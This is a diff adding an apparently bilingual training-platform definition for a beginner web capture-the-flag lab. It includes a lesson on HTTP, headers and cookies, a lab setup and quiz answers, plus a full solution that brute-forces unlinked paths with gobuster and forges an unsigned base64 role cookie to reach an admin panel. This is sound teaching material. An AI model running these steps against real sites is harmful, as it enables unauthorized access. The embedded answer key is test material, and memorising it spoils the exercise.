@@ -1,0 +1,142 @@
+id: f04-web
+path: fondamenti
+area: web
+level: facile
+score: 4
+order: 4
+tags: [http, header, cookie, gobuster, javascript]
+guides: [web-recon]
+cwes: [565, 200, 615, 540]
+title: {it: "F04 · Basi del web", en: "F04 · Web basics"}
+summary:
+  it: "Richieste e risposte HTTP, header, codice lato client, scoperta di percorsi e cookie di cui il server si fida troppo."
+  en: "HTTP requests and responses, headers, client-side code, path discovery and cookies the server trusts too much."
+lesson:
+  it: |
+    ## HTTP in breve
+    Il browser manda una **richiesta** (metodo, percorso, header, a volte un corpo) e riceve una **risposta**
+    (codice di stato, header, corpo). Con `curl` le vedi senza filtri:
+    - `curl -i http://host/` mostra anche gli header della risposta; `-v` mostra tutto lo scambio.
+    - `curl -b "nome=valore" http://host/` invia un cookie; `-H "Header: valore"` un header.
+
+    ## Cosa guardare sempre
+    1. **Header della risposta**: `Server`, `X-Powered-By` e header custom spesso rivelano software e segreti.
+    2. **Sorgente della pagina e file JavaScript**: commenti, endpoint di API, chiavi dimenticate.
+    3. **Percorsi non linkati**: `gobuster dir -u http://host -w /usr/share/wordlists/dirb/common.txt`
+       prova migliaia di nomi comuni.
+
+    ## Cookie e fiducia
+    Un cookie è solo testo che il **client controlla**. Se il server ci scrive dentro il ruolo dell'utente
+    senza firmarlo (es. base64 di `{"ruolo":"ospite"}`), basta modificarlo per diventare admin (CWE-565).
+    Per decodificare: `echo 'eyJ...' | base64 -d`. Per ricodificare: `echo -n '{...}' | base64`.
+  en: |
+    ## HTTP in short
+    The browser sends a **request** (method, path, headers, sometimes a body) and gets a **response**
+    (status code, headers, body). With `curl` you see them unfiltered:
+    - `curl -i http://host/` also shows response headers; `-v` shows the whole exchange.
+    - `curl -b "name=value" http://host/` sends a cookie; `-H "Header: value"` sends a header.
+
+    ## Always look at
+    1. **Response headers**: `Server`, `X-Powered-By` and custom headers often reveal software and secrets.
+    2. **Page source and JavaScript files**: comments, API endpoints, forgotten keys.
+    3. **Unlinked paths**: `gobuster dir -u http://host -w /usr/share/wordlists/dirb/common.txt`
+       tries thousands of common names.
+
+    ## Cookies and trust
+    A cookie is just text the **client controls**. If the server stores the user's role in it
+    without signing it (e.g. base64 of `{"role":"guest"}`), editing it is enough to become admin (CWE-565).
+    Decode: `echo 'eyJ...' | base64 -d`. Re-encode: `echo -n '{...}' | base64`.
+briefing:
+  it: |
+    Il nuovo portale clienti di *Lumen Grafica* è su **http://10.66.14.10/**. Lo sviluppatore giura che è sicuro.
+    Trova tre cose:
+    1. un segreto che il server manda in **ogni risposta** senza che il browser lo mostri;
+    2. una cartella di lavoro **non linkata** da nessuna parte;
+    3. il **pannello admin**: entraci senza conoscere nessuna password.
+  en: |
+    *Lumen Grafica*'s new customer portal is at **http://10.66.14.10/**. The developer swears it is secure.
+    Find three things:
+    1. a secret the server sends in **every response** without the browser showing it;
+    2. a working folder **not linked** anywhere;
+    3. the **admin panel**: get in without knowing any password.
+networks:
+  - {name: lan, subnet: 10.66.14.0/24, attacker: true}
+hosts:
+  - {name: portal, build: app, hostname: portale, ips: {lan: 10.66.14.10}, mem_mb: 48, cpus: 0.5}
+flags:
+  - {id: header, title: {it: "Header nascosto", en: "Hidden header"}, points: 15, host: portal, path: /app/data/header.txt, mode: "0644"}
+  - {id: dir, title: {it: "Cartella non linkata", en: "Unlinked folder"}, points: 15, host: portal, path: /app/data/dev.txt, mode: "0644"}
+  - {id: admin, title: {it: "Pannello admin", en: "Admin panel"}, points: 30, host: portal, path: /app/data/admin.txt, mode: "0644"}
+questions:
+  - {id: api, points: 5, prompt: {it: "Quale endpoint API vecchio è citato nel JavaScript del sito?", en: "Which old API endpoint is mentioned in the site's JavaScript?"}, answers: ["/api/v0/utenti", "api/v0/utenti"]}
+  - {id: cookie, points: 5, prompt: {it: "Quale campo del cookie di sessione decide i permessi?", en: "Which session-cookie field decides permissions?"}, answers: ["ruolo", "role"]}
+hints:
+  - {cost: 3, text: {it: "`curl -i http://10.66.14.10/`: leggi gli header uno per uno.", en: "`curl -i http://10.66.14.10/`: read the headers one by one."}}
+  - {cost: 5, text: {it: "`gobuster dir` con la wordlist `dirb/common.txt` trova la cartella di lavoro.", en: "`gobuster dir` with the `dirb/common.txt` wordlist finds the working folder."}}
+  - {cost: 10, text: {it: "Soluzione: entra come ospite su /login, decodifica il cookie `sessione` (base64 JSON), metti `\"ruolo\":\"admin\"`, ricodifica e visita /admin.", en: "Solution: log in as guest at /login, decode the `sessione` cookie (base64 JSON), set `\"ruolo\":\"admin\"`, re-encode and visit /admin."}}
+
+solution:
+  it: |
+    ## 1. L'header nascosto
+    ```
+    curl -i http://10.66.14.10/
+    ```
+    `-i` mostra anche gli header della risposta. Uno si chiama **X-Debug-Token** e contiene la flag: un header di debug lasciato acceso in produzione.
+
+    ## 2. Il JavaScript e la cartella non linkata
+    ```
+    curl http://10.66.14.10/static/app.js
+    ```
+    Un commento cita il vecchio endpoint **/api/v0/utenti**. Per le cartelle non linkate si usa un *brute force* di nomi comuni:
+    ```
+    gobuster dir -u http://10.66.14.10/ -w /usr/share/wordlists/dirb/common.txt
+    ```
+    Trova **/dev**: `curl http://10.66.14.10/dev/` mostra gli appunti di sviluppo con la flag.
+
+    ## 3. Il pannello admin
+    `robots.txt` cita `/admin`, che però ti rifiuta. Entra come ospite e guarda il cookie:
+    ```
+    curl -i http://10.66.14.10/login
+    ```
+    `Set-Cookie: sessione=eyJ1dGVudGUiOi...` Decodificalo:
+    ```
+    echo 'eyJ1dGVudGUiOi...' | base64 -d
+    ```
+    Esce `{"utente": "ospite", "ruolo": "ospite"}`: il campo **ruolo** decide i permessi, e il cookie **non è firmato**. Il server si fida di quello che gli mandi. Creane uno tuo:
+    ```
+    TOK=$(echo -n '{"utente":"ospite","ruolo":"admin"}' | base64 -w0)
+    curl -b "sessione=$TOK" http://10.66.14.10/admin
+    ```
+    *Lezione:* tutto ciò che sta nel browser (cookie, campi nascosti, JavaScript) è controllato dall'utente. I permessi vanno decisi sul server, o il cookie va firmato.
+  en: |
+    ## 1. The hidden header
+    ```
+    curl -i http://10.66.14.10/
+    ```
+    `-i` also prints the response headers. One is **X-Debug-Token** and holds the flag: a debug header left on in production.
+
+    ## 2. The JavaScript and the unlinked folder
+    ```
+    curl http://10.66.14.10/static/app.js
+    ```
+    A comment mentions the old endpoint **/api/v0/utenti**. Unlinked folders are found by *brute forcing* common names:
+    ```
+    gobuster dir -u http://10.66.14.10/ -w /usr/share/wordlists/dirb/common.txt
+    ```
+    It finds **/dev**: `curl http://10.66.14.10/dev/` shows the developer notes with the flag.
+
+    ## 3. The admin panel
+    `robots.txt` mentions `/admin`, which refuses you. Log in as guest and look at the cookie:
+    ```
+    curl -i http://10.66.14.10/login
+    ```
+    `Set-Cookie: sessione=eyJ1dGVudGUiOi...` Decode it:
+    ```
+    echo 'eyJ1dGVudGUiOi...' | base64 -d
+    ```
+    You get `{"utente": "ospite", "ruolo": "ospite"}`: the **ruolo** (role) field decides permissions, and the cookie is **not signed**. The server trusts whatever you send. Forge your own:
+    ```
+    TOK=$(echo -n '{"utente":"ospite","ruolo":"admin"}' | base64 -w0)
+    curl -b "sessione=$TOK" http://10.66.14.10/admin
+    ```
+    *Lesson:* everything in the browser (cookies, hidden fields, JavaScript) is user-controlled. Permissions must be decided server-side, or the cookie must be signed.
